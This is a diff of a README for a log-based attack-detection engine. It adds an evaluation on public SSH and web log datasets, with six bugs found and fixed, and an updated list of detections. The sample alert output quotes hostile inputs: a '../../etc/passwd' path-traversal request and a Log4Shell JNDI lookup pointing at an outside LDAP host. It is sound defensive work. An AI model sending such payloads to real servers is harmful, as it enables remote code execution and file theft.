@@ -46,7 +46,7 @@ access.log: web-access, 52 lines, 52 events, 0 unreadable
     14:02:20 high     path-traversal from 203.0.113.66: GET /download?file=../../etc/passwd -> 200 (answered normally: check whether it worked, encoded 2x)
     14:02:20 high     sensitive-file from 203.0.113.66: GET /download?file=../../etc/passwd -> 200 (answered normally: check whether it worked, encoded 2x)
 
-[LOW] score 25 | 2026-11-27 14:02-14:02 | ip:198.51.100.77
+[MEDIUM] score 25 | 2026-11-27 14:02-14:02 | ip:198.51.100.77
   story:      Initial Access
   techniques: T1190
     14:02:30 medium   log4shell from 198.51.100.77: GET / with user agent ${jndi:ldap://203.0.113.200:1389/Exploit} -> 200 (in a header: the status can't tell if it worked)
@@ -58,12 +58,77 @@ password guesser is CRITICAL because it got in. Without
 `--trust-proxy`, the guessing and the customers' logins would all be
 blamed on the load balancer.
 
+## On real logs
+
+Made-up demos only show that the rules do what I meant. So the engine was
+also run on three public datasets of real logs
+([eval/real_data.py](eval/real_data.py) downloads them into the git-ignored
+`data/` folder; full report with IPs masked:
+[results/REAL_DATA.md](results/REAL_DATA.md)):
+
+| Dataset | What it is | Answer key? |
+|---|---|---|
+| [Loghub OpenSSH](https://github.com/logpai/loghub/tree/master/OpenSSH) | 2,000 lines from a real SSH server under attack | **yes**: Loghub labels every line's message type |
+| [Elastic apache_logs](https://github.com/elastic/examples/tree/master/Common%20Data%20Formats/apache_logs) | 10,000 access-log lines from a real website, May 2015 | no: alerts reviewed by hand |
+| [SecRepo](http://www.secrepo.com/self.logs/) access logs | another real website, 1-7 March 2017 (8,044 lines) | no: **held out**, chosen before looking and run once, after the fixes |
+
+**The first run found six real problems:**
+
+| | first run | after the fixes |
+|---|---|---|
+| SSH attempts counted (answer key: 532) | 521 | **532** |
+| SSH brute-force IPs found (answer key: 11) | 9 | **11**, no false alarms |
+| SSH incidents | **1**: all 9 attackers merged | 11, one per attacker, each HIGH |
+| Elastic: false alarms | 2 of 2 alerts | **0** |
+| Elastic: WordPress and admin-panel probing by 34 IPs over 4 days | missed | caught (one WordPress alert) |
+
+1. **`message repeated 5 times: [ Failed password ... ]` counted as 1
+   attempt.** It hid both missed SSH attackers. The SSH tools in my
+   [ssh-detection-eval](https://github.com/rrahulvenkat/ssh-detection-eval)
+   series had found and fixed this, but the fix never reached the lesson
+   code this engine was copied from.
+2. **A username starting with a space** (`invalid user  0101`) wasn't read.
+   Usernames are now matched greedily and the IP taken from the last
+   `from <ip> port <n>`, which also stops a fake IP in the username from
+   framing someone else.
+3. **Correlation merged strangers.** The 9 attackers all guessed `root` and
+   `admin`, and correlation linked alerts that share a user, so 9 unrelated
+   attackers became one incident. A failed login's username is the
+   attacker's guess, not who they are, so failed logins now link by IP
+   only.
+4. **An incident could be rated below its own alert.** One HIGH brute-force
+   alert scored as a MEDIUM incident, so a server with 11 attackers exited
+   with "nothing serious". An incident is now never below its worst alert.
+5. **Both web alerts were false positives:** browser user agents such as
+   `Opera Mini/2.1; U; id)`, where `id` is the language code for
+   Indonesian, matched the command-injection pattern. Command injection is
+   no longer looked for in user agents (Shellshock still is).
+6. **Botnet-style probing slipped past every per-IP rule.** Dozens of IPs
+   each asked for `/wp-login.php` or `/administrator/` once or twice. A new
+   rule counts *different IPs* getting 404s for software the site doesn't
+   run.
+
+**The held-out week** (run after the fixes): 2 alerts, both real. 173 IPs
+probed for WordPress over the week, and one IP enumerated log-archive file
+names (20 misses in 29 seconds; probably a download script on a site that
+publishes datasets, so real behaviour but not an attack). The review also
+found what the engine **missed**: a probe for SQL errors made only of
+quotes, a few WordPress plugin and PrestaShop exploit paths, each a single
+request answered with 404. And the probing alert fires once at 5 IPs, so it
+reports "5 different IPs" for a campaign that reached 173.
+
+**Read this with care:** fixes 1-6 were made after seeing the SSH and
+Elastic data, so their scores there aren't independent. That's why the
+SecRepo week was held out. Windows and CloudTrail weren't tested: public
+datasets for them come as `.evtx` files or Winlogbeat JSON, and this engine
+reads `wevtutil` XML, so that needs a converter first.
+
 ## What it detects
 
 | Log | Parser | Detections |
 |---|---|---|
 | SSH (syslog `auth.log`) | `SyslogSSHParser` | brute force, login after brute force, login from a new IP |
-| Web access logs (Apache/Nginx "combined") | `WebAccessParser` | SQL injection, path traversal, XSS, command injection, Log4Shell, Shellshock, sensitive files (rated by the response status), scanner tools, wordlist scanning, login-form brute force |
+| Web access logs (Apache/Nginx "combined") | `WebAccessParser` | SQL injection, path traversal, XSS, command injection, Log4Shell, Shellshock, sensitive files (rated by the response status), scanner tools, wordlist scanning, probing spread across many IPs, login-form brute force |
 | Windows event XML (`wevtutil`) | `WindowsEventParser` | RDP brute force, cleared logs, new admins, suspicious services, encoded PowerShell |
 | AWS CloudTrail (JSON lines) | `CloudTrailParser` | console login without MFA, sensitive actions (new keys, policies, logging turned off) |
 | any | | unusual login volume and unusual hours, against each user's own baseline |
@@ -80,6 +145,7 @@ log-detection-engine auth.log security.xml --year 2026 --alerts
 python -m detection_engine.web                      # the web demo: an attack on a shop
 python -m detection_engine.windows                  # the Windows demo: an RDP intrusion
 pytest                                              # or: python tests/test_engine.py
+python eval/real_data.py --download                 # the real-data evaluation
 ```
 
 Each file's format is detected on its own, then events from every file go
@@ -122,4 +188,5 @@ and expect the lessons and the engine to differ over time.
   there are invisible (see section 8 of `web.py`).
 - Signatures catch the bulk of automated attacks, not a patient attacker.
 - The demos use made-up logs (documentation and private IP ranges only).
-  The rules haven't been measured against real traffic yet.
+  Real data has only been tested for SSH and web logs, on three public
+  datasets (above); only the SSH one has an answer key.
